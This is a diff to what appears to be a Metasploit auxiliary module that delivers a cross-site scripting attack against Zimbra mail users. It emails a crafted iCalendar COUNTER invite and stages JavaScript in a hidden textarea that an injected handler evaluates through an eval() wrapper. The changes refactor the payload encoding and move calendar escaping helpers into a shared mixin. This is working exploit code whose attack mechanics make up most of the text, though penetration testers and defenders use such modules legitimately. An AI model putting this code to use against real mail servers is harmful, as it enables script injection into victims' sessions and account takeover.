@@ -5,13 +5,17 @@
 # Current source: https://github.com/rapid7/metasploit-framework
 ##
 
+require 'cgi'
+require 'json'
 require 'rex/random_identifier'
 require 'uri'
+require 'msf/core/exploit/remote/http/zimbra/calendar'
 require 'msf/core/exploit/remote/http/zimbra/xss'
 
 class MetasploitModule < Msf::Auxiliary
   include Msf::Exploit::Remote::HttpServer
   include Msf::Exploit::Remote::SMTPDeliver
+  include Msf::Exploit::Remote::HTTP::Zimbra::Calendar
   include Msf::Exploit::Remote::HTTP::Zimbra::Xss
   prepend Msf::Exploit::Remote::AutoCheck
 
@@ -82,6 +86,7 @@ class MetasploitModule < Msf::Auxiliary
         OptBool.new('EXIT_ON_CALLBACK', [true, 'Finish PROBE after its first valid callback', true], conditions: ['ACTION', '==', 'PROBE'])
       ]
     )
+    # SMTPDeliver registers a single OptAddress RHOST for the chosen relay.
     deregister_options('RHOSTS')
   end
 
@@ -233,7 +238,7 @@ class MetasploitModule < Msf::Auxiliary
     return reason if reason
 
     %w[MAILFROM MAILTO SUBJECT].each do |name|
-      reason = text_error(datastore[name], name, name == 'SUBJECT' ? 512 : 320)
+      reason = text_error(datastore[name], name, name == 'SUBJECT' ? MAX_HEADER_TEXT_BYTES : MAX_ADDRESS_BYTES)
       return reason if reason
     end
     # These are ordinary envelope addresses; the quoted From carrier is built later.
@@ -242,7 +247,7 @@ class MetasploitModule < Msf::Auxiliary
       return "#{name} must be an unquoted ASCII email address with a hostname domain" unless value.ascii_only? && value.match?(URI::MailTo::EMAIL_REGEXP)
     end
 
-    reason = text_error(datastore['UID'].to_s, 'UID', 512, allow_empty: true)
+    reason = text_error(datastore['UID'].to_s, 'UID', MAX_HEADER_TEXT_BYTES, allow_empty: true)
     return reason if reason
     return "SEQUENCE must be between 0 and #{MAX_SEQUENCE}" unless datastore['SEQUENCE'].between?(0, MAX_SEQUENCE)
 
@@ -374,9 +379,10 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def stage_html(javascript, stage_id)
-    # Keep the script as textarea text, including a literal </textarea> in CUSTOM.
-    # The From handler retrieves the decoded value through the matching element ID.
-    escaped = javascript.gsub('&', '&amp;').gsub('<', '&lt;').gsub('>', '&gt;')
+    # JSON preserves the exact script across HTML's newline/NUL normalization;
+    # HTML escaping then keeps closing tags and entities inside the textarea.
+    # The From handler evaluates this wrapper through the matching element ID.
+    escaped = CGI.escapeHTML("eval(#{JSON.generate(javascript, ascii_only: true)})")
     %(<textarea id=#{stage_id} style="display:none">#{escaped}</textarea>)
   end
 
@@ -387,41 +393,24 @@ class MetasploitModule < Msf::Auxiliary
     [
       'BEGIN:VCALENDAR',
       'VERSION:2.0',
-      "PRODID:-//#{ical_text(Faker::App.name)}//#{Faker::App.version}//EN",
+      "PRODID:-//#{zimbra_ical_text(Faker::App.name)}//#{Faker::App.version}//EN",
       'METHOD:COUNTER',
       'BEGIN:VEVENT',
-      "UID:#{ical_text(context[:uid])}",
+      "UID:#{zimbra_ical_text(context[:uid])}",
       "DTSTAMP:#{context[:stamp]}",
       "SEQUENCE:#{context[:sequence]}",
       "DTSTART:#{context[:start_time]}",
       "DTEND:#{context[:end_time]}",
       "ORGANIZER:mailto:#{context[:recipient]}",
       "ATTENDEE;PARTSTAT=TENTATIVE:mailto:#{attendee}",
-      "SUMMARY:Proposed time #{ical_text(context[:uid])}",
+      "SUMMARY:Proposed time #{zimbra_ical_text(context[:uid])}",
       'END:VEVENT',
       'END:VCALENDAR'
-    ].map { |field| fold_ical(field) }.join("\r\n") + "\r\n"
-  end
-
-  def ical_text(value)
-    value.gsub(/[\\;,]/) { |character| "\\#{character}" }
+    ].map { |field| zimbra_ical_fold(field) }.join("\r\n") + "\r\n"
   end
 
   def uri_encode_address(address)
-    address.bytes.map do |byte|
-      character = byte.chr
-      character.match?(/[A-Za-z0-9@.]/) ? character : format('%%%02X', byte)
-    end.join
-  end
-
-  def fold_ical(line)
-    # RFC 5545 section 3.1 recommends a 75-octet limit, including continuation whitespace.
-    chunks = [String.new]
-    line.each_char do |character|
-      chunks << ' '.dup if chunks.last.bytesize + character.bytesize > 75
-      chunks.last << character
-    end
-    chunks.join("\r\n")
+    URI::DEFAULT_PARSER.escape(address, /[^A-Za-z0-9@.]/)
   end
 
   def report_smtp_service
